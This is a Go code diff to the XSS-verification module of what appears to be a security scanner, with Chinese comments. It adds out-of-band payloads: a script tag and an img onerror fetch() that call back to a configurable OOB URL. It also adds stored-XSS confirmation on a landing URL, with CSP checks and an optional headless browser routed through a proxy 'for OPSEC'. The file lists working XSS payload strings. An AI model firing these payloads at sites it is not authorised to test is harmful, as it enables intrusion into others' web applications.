@@ -19,9 +19,11 @@ import (
 // XSSOptions 是 XSS 验证的可选项：Browser=true 时反射命中后自动跑无头浏览器
 // 执行断言（本机无浏览器自动跳过）；ProxyURL 让浏览器探针走平台出口（OPSEC）。
 type XSSOptions struct {
-	Browser  bool
-	ProxyURL string
-	Spec     *TargetSpec
+	Browser        bool
+	ProxyURL       string
+	StoreVerifyURL string
+	OOBURL         string
+	Spec           *TargetSpec
 }
 
 func RunXSS(ctx context.Context, client *http.Client, targetURL, param, token string, opts ...XSSOptions) *Result {
@@ -51,6 +53,13 @@ func RunXSS(ctx context.Context, client *http.Client, targetURL, param, token st
 		"\" onfocus=alert(1) autofocus=\" " + marker,
 		"<details/open/ontoggle=alert(1)>" + marker,
 		"javascript:alert(1)//" + marker,
+	}
+	if strings.TrimSpace(xo.OOBURL) != "" {
+		oob := strings.TrimSpace(xo.OOBURL)
+		defaults = append(defaults,
+			`"><script src="`+oob+`?m=`+marker+`"></script>`,
+			`"><img src=x onerror="fetch('`+oob+`?m=`+marker+`')">`,
+		)
 	}
 	if ctxProbe != "none" {
 		cands := payload.SynthesizeAdaptivePayloads(payload.AdaptiveSpec{
@@ -208,6 +217,7 @@ func RunXSS(ctx context.Context, client *http.Client, targetURL, param, token st
 				ParamIn:  paramIn,
 				Param:    param,
 				Payload:  matchedPayload,
+				BaseBody: spec.BaseBody,
 				Headers:  spec.Headers,
 			})
 			probes = append(probes, ProbeResult{
@@ -251,6 +261,40 @@ func RunXSS(ctx context.Context, client *http.Client, targetURL, param, token st
 		r := joinProbes("xss", token, probes, "")
 		r.Note = "参数有回显但已转义——本组探针无法确认 XSS。"
 		return finalizeResultFlags(r, wafBlocked, rateLimited)
+	}
+	if !rawReflection && strings.TrimSpace(xo.StoreVerifyURL) != "" {
+		st, sBody, sHdr, _, sErr := doSpecProbe(ctx, client, strings.TrimSpace(xo.StoreVerifyURL), "", "", TargetSpec{Method: http.MethodGet, Headers: spec.Headers})
+		if sErr == nil && st > 0 && strings.Contains(sBody, marker) {
+			ct := strings.ToLower(sHdr.Get("Content-Type"))
+			if !strings.Contains(ct, "application/json") && !strings.Contains(ct, "text/plain") {
+				for _, sig := range rawTagSignatures {
+					if strings.Contains(sBody, sig) && !strings.Contains(sBody, strings.ReplaceAll(sig, "<", "&lt;")) {
+						rawReflection = true
+						strict = strictCSP(sHdr.Get("Content-Security-Policy"))
+						probes = append(probes, ProbeResult{
+							Name: "stored_xss_landing", Injected: marker, Hit: !strict,
+							Detail: verdictText(!strict, "Stored XSS verified on landing URL ("+marker+")", "Stored XSS reflected on landing URL under strict CSP"),
+						})
+						if xo.Browser {
+							bres := ProbeBrowserSpec(ctx, BrowserExecRequest{
+								ProbeURL: strings.TrimSpace(xo.StoreVerifyURL),
+								ProxyURL: xo.ProxyURL,
+								Method:   http.MethodGet,
+								Headers:  spec.Headers,
+							})
+							probes = append(probes, ProbeResult{Name: "stored_browser_exec", Injected: marker, Hit: bres.Executed, Detail: bres.Detail})
+							if bres.Executed {
+								return finalizeResultFlags(joinProbes("xss", token, probes, "Stored XSS browser execution confirmed"), wafBlocked, rateLimited)
+							}
+						}
+						if !strict {
+							return finalizeResultFlags(joinProbes("xss", token, probes, "Stored XSS landing verification confirmed"), wafBlocked, rateLimited)
+						}
+						break
+					}
+				}
+			}
+		}
 	}
 	return finalizeResultFlags(joinProbes("xss", token, probes, ""), wafBlocked, rateLimited)
 }
